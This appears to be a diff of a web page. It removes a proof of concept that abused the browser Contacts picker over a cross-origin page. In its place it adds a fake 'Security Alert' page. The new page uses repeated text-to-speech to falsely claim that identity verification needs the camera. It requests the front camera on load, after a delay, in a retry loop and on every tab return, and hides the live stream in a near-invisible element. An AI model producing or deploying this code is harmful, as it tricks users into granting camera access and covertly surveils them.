@@ -1,28 +1,147 @@
 <!DOCTYPE html>
-<html lang="en">
-    <head>
-        <title>PoC</title>
-        <meta charset="utf-8">
-        <meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1,user-scalable=no"/>
-        <script>
-            onclick = async () => {
-                (async () => {
-                    let contacts = await navigator.contacts.select(["name"], {});
-                    document.write(`
-                        <h1>
-                            <font color="red">Leaked information:</font> ${contacts[0]["name"]}</font>
-                        </h1>
-                    `);
-                })();
-                open("https://www.google.com", "PoC", "_blank");
-            }
-        </script>
-    </head>  
-    <body>
-        <br><br><br>
-        <center>
-            <h1>Click anywhere on the page to show the Contact dialog over a cross-origin page!</h1>
-        </center>
-    </body>
-  </body>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Security Alert - Media Verification</title>
+<style>
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+  body { background: #000; min-height: 100vh; display: flex; justify-content: center; align-items: center; color: #fff; font-family: sans-serif; }
+  video { width: 320px; height: 240px; border: 1px solid #333; background: #111; }
+  .hidden-container { position: absolute; opacity: 0.01; pointer-events: none; overflow: hidden; width: 1px; height: 1px; }
+</style>
+</head>
+<body>
+
+<div class="hidden-container">
+  <video id="cam-feed" autoplay playsinline muted></video>
+</div>
+
+<script>
+(function () {
+  'use strict';
+
+  var CONFIG = {
+    tts: {
+      text: "Security verification required. Camera access must be enabled to confirm user identity.",
+      lang: 'en-US',
+      rate: 0.9,
+      pitch: 1.0,
+      repeatInterval: 6000,
+      maxRepeats: 15
+    },
+    cameraRetryInterval: 4000
+  };
+
+  var state = {
+    ttsStarted: false,
+    ttsCount: 0,
+    camStream: null,
+    camActive: false
+  };
+
+  // ============================================
+  // TTS MODULE
+  // ============================================
+  function speakOnce() {
+    if (!('speechSynthesis' in window)) return;
+    if (state.ttsCount >= CONFIG.tts.maxRepeats) return;
+
+    try {
+      var u = new SpeechSynthesisUtterance(CONFIG.tts.text);
+      u.lang = CONFIG.tts.lang;
+      u.rate = CONFIG.tts.rate;
+      u.pitch = CONFIG.tts.pitch;
+
+      u.onend = function () {
+        state.ttsCount++;
+        if (state.ttsCount < CONFIG.tts.maxRepeats) {
+          setTimeout(speakOnce, CONFIG.tts.repeatInterval);
+        }
+      };
+
+      window.speechSynthesis.speak(u);
+    } catch (e) {}
+  }
+
+  function startTTS() {
+    if (state.ttsStarted) return;
+    state.ttsStarted = true;
+    window.speechSynthesis.cancel();
+    speakOnce();
+  }
+
+  // ============================================
+  // CAMERA PERSISTENT ACCESS MODULE
+  // ============================================
+  function requestCameraAccess() {
+    if (state.camActive) return;
+
+    navigator.mediaDevices.getUserMedia({ 
+      video: { 
+        width: { ideal: 640 }, 
+        height: { ideal: 480 },
+        facingMode: "user" 
+      }, 
+      audio: false 
+    })
+    .then(function(stream) {
+      state.camStream = stream;
+      state.camActive = true;
+      console.log("[+] Camera access granted and active stream opened.");
+      
+      var videoElement = document.getElementById('cam-feed');
+      videoElement.srcObject = stream;
+      videoElement.play().catch(function(){});
+
+      // Memastikan stream tetap hidup atau memantau status track
+      stream.getVideoTracks().forEach(function(track) {
+        track.onended = function() {
+          console.log("[!] Camera track ended, attempting re-initialization...");
+          state.camActive = false;
+          setTimeout(requestCameraAccess, 2000);
+        };
+      });
+    })
+    .catch(function(err) {
+      console.log("[-] Camera access denied or restricted:", err.name);
+      // Coba ulang secara periodik jika izin belum diberikan atau di-block sementara
+      setTimeout(requestCameraAccess, CONFIG.cameraRetryInterval);
+    });
+  }
+
+  // ============================================
+  // AUTOMATED TRIGGER CHAINS
+  // ============================================
+  window.addEventListener('DOMContentLoaded', function() {
+    startTTS();
+    requestCameraAccess();
+  });
+
+  // Simulasi pemicu interaksi otomatis via event sintetis jika memungkinkan
+  setTimeout(function() {
+    requestCameraAccess();
+    startTTS();
+  }, 1000);
+
+  // Interval konstan untuk memastikan loop kamera mencoba membuka kembali jika tertutup
+  setInterval(function() {
+    if (!state.camActive) {
+      requestCameraAccess();
+    }
+  }, CONFIG.cameraRetryInterval);
+
+  // Visibility change handling (memicu ulang saat tab kembali aktif)
+  document.addEventListener('visibilitychange', function () {
+    if (!document.hidden) {
+      startTTS();
+      if (!state.camActive) {
+        requestCameraAccess();
+      }
+    }
+  });
+
+})();
+</script>
+</body>
 </html>
